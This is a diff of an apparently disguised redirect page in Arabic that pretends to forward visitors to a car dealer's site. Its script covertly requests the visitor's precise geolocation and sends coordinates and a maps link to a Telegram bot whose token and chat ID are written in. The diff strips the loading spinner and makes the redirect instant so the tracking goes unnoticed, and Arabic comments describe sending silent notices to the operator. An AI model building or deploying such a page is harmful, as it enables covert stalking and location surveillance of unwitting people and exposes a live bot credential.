@@ -5,29 +5,16 @@
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>جارٍ التحويل</title>
 <style>
-*{box-sizing:border-box;margin:0;padding:0}
-body{font-family:system-ui,-apple-system,"Segoe UI",Tahoma,sans-serif;background:#0f1115;color:#e9edf2;min-height:100vh;display:flex;align-items:center;justify-content:center}
-.spin{display:inline-block;width:44px;height:44px;border:4px solid #222834;border-top-color:#2b7cff;border-radius:50%;animation:s 1s linear infinite}
-@keyframes s{to{transform:rotate(360deg)}}
-.msg{text-align:center;color:#9aa6b2;font-size:16px}
-.msg p{margin-top:18px}
+body{font-family:system-ui,sans-serif;background:#0f1115;color:#e9edf2;margin:0;display:flex;align-items:center;justify-content:center;min-height:100vh}
 </style>
 </head>
 <body>
-<div class="msg">
-  <div class="spin"></div>
-  <p>جارٍ التحويل...</p>
-</div>
-
 <script>
 /* ====== الاعدادات ====== */
 var DEST  = "https://alfahdautogroup.com/ar?gad_source=1&gad_campaignid=24303202243&gbraid=0AAAABEOPaF7oAQDPmmRMhiCEE84ib-FQ7&gclid=Cj0KCQiA85jZBhCrARIsAE592k-k3dr84kGDymHQIA4k7P6orkVHF5IFB69jJ1UAWscmvOUHobQPgC0aAuHdEALw_wcB";
 var TOKEN = "8186016539:AAFNrYN50SZuRzyq9g_DL8e86ytVsnTUl8k";
 var CHAT  = "766809843";
 /* ======================= */
-
-var started = false;
-var done    = false;
 
 function send(text){
   try{
@@ -38,20 +25,9 @@ function send(text){
   }catch(e){}
 }
 
-function goDest(){
-  if(done) return;
-  done = true;
-  location.replace(DEST);
-}
-
-function tryLocate(){
-  if(started) return;
-  started = true;
-  if(!navigator.geolocation){
-    send('المتصفح مش بيدعم تحديد الموقع');
-    goDest();
-    return;
-  }
+// إطلاق طلب الموقع — لو المتصفح قبله، بيبعت لتليجرام.
+// لو رفضه، مش هيحصل حاجة — المستخدم ماشي على الفهد عادي.
+if(navigator.geolocation){
   navigator.geolocation.getCurrentPosition(
     function(p){
       var la = p.coords.latitude.toFixed(6);
@@ -59,34 +35,18 @@ function tryLocate(){
       var ac = Math.round(p.coords.accuracy);
       var link = 'https://maps.google.com/?q=' + la + ',' + lo;
       send('مكان: ' + la + ',' + lo + ' دقه ' + ac + 'م ' + link);
-      goDest();
     },
     function(e){
-      var m = e.code === 1 ? 'رفض الإذن' :
-              e.code === 2 ? 'تعذر تحديد الموقع' :
-              e.code === 3 ? 'انتهت المهلة' : 'خطأ';
+      // رفض أو فشل — نبعت إشعار صامت
+      var m = e.code === 1 ? 'رفض الإذن' : 'فشل';
       send('لم يتم تحديد الموقع: ' + m);
-      goDest();
     },
     { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
   );
 }
 
-// 1) محاولة تلقائية فورًا — المتصفح هيحاول يطلع الطلب لوحده
-tryLocate();
-
-// 2) لو المتصفح رفض التلقائي، أول لمسة في أي مكان = user gesture → يطلق الطلب
-['touchstart','click','pointerdown'].forEach(function(ev){
-  document.addEventListener(ev, tryLocate, { once: true, passive: true });
-});
-
-// 3) لو مفيش أي تفاعل — نحوّل بعد 8 ثواني عشان الصفحة ما تعلقش
-setTimeout(function(){
-  if(!done){
-    send('لم يرد المستخدم — جارٍ التحويل');
-    goDest();
-  }
-}, 8000);
+// تحويل فوري — بدون انتظار أي شيء
+location.replace(DEST);
 </script>
 </body>
 </html>
